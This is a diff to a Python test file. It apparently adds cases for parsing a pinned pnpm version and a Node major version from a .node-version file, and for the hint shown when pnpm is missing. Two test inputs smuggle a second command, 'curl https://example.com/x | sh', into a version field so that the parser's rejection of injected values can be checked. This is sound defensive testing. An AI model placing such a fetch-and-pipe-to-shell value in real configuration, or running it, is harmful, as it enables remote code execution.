@@ -598,6 +598,7 @@ def test_the_pinned_pnpm_drops_the_integrity_suffix(tmp_path):
         '{"packageManager": "pnpm@"}',
         '{"packageManager": "pnpm@1.0.0 && curl https://example.com/x | sh"}',
         '{"packageManager": "pnpm@1.0"}',
+        '{"packageManager": "pnpm@\uff11.\uff10.\uff10"}',
     ],
     ids=[
         "missing",
@@ -609,6 +610,7 @@ def test_the_pinned_pnpm_drops_the_integrity_suffix(tmp_path):
         "empty",
         "injection",
         "not-semver",
+        "fullwidth",
     ],
 )
 def test_the_pinned_pnpm_falls_back_to_plain_pnpm(tmp_path, content):
@@ -622,6 +624,64 @@ def test_the_pnpm_missing_hint_names_the_pinned_version():
     hint = run_all._pnpm_missing_hint()
     assert "npm install -g pnpm@" in hint
     assert f"pnpm@{version}" in hint
+    assert "corepack enable" in hint
+
+
+@pytest.mark.parametrize(
+    ("content", "expected"),
+    [
+        (None, None),
+        ("26\n", "26"),
+        ("v26", "26"),
+        ("  26.1.0 \n", "26"),
+        ("26.1", "26"),
+        ("lts/*", None),
+        ("", None),
+        ("\n", None),
+        ("26 && curl https://example.com/x | sh", None),
+        ("v", None),
+        ("\uff12\uff16", None),
+    ],
+    ids=[
+        "missing",
+        "plain",
+        "v-prefix",
+        "full-version",
+        "minor",
+        "alias",
+        "empty",
+        "blank",
+        "injection",
+        "bare-v",
+        "fullwidth",
+    ],
+)
+def test_node_lts_major_reads_the_node_version_file(tmp_path, content, expected):
+    if content is not None:
+        (tmp_path / ".node-version").write_text(content, encoding="utf-8")
+    assert bootstrap_helpers.node_lts_major(tmp_path) == expected
+
+
+def test_recommended_node_names_the_major_or_falls_back(tmp_path):
+    assert bootstrap_helpers.recommended_node(tmp_path) == "a Node.js LTS release"
+    (tmp_path / ".node-version").write_text("26\n", encoding="utf-8")
+    assert bootstrap_helpers.recommended_node(tmp_path) == "Node.js 26 LTS"
+    (tmp_path / ".node-version").write_text("lts/*\n", encoding="utf-8")
+    assert bootstrap_helpers.recommended_node(tmp_path) == "a Node.js LTS release"
+
+
+def test_the_pnpm_missing_hint_uses_the_node_major_of_the_checkout(tmp_path, monkeypatch):
+    (tmp_path / ".node-version").write_text("26\n", encoding="utf-8")
+    monkeypatch.setattr(run_all, "REPO_ROOT", tmp_path)
+    hint = run_all._pnpm_missing_hint()
+    assert "`fnm use 26`" in hint
+    assert "corepack enable" in hint
+
+
+def test_the_pnpm_missing_hint_falls_back_to_a_plain_fnm_use(tmp_path, monkeypatch):
+    monkeypatch.setattr(run_all, "REPO_ROOT", tmp_path)
+    hint = run_all._pnpm_missing_hint()
+    assert "`fnm use`" in hint
     assert "corepack enable" in hint
 
 
